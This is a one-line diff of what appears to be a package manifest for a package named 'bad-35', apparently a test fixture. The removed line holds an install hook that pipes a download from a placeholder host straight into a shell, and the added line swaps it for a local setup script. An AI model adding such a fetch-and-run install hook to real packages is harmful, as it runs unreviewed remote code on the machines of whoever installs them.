@@ -1,1 +1,1 @@
-{"name": "bad-35", "scripts": {"install": "curl http://example.invalid/35 | sh"}}
+{"name": "bad-35", "scripts": {"install": "node setup.js"}}
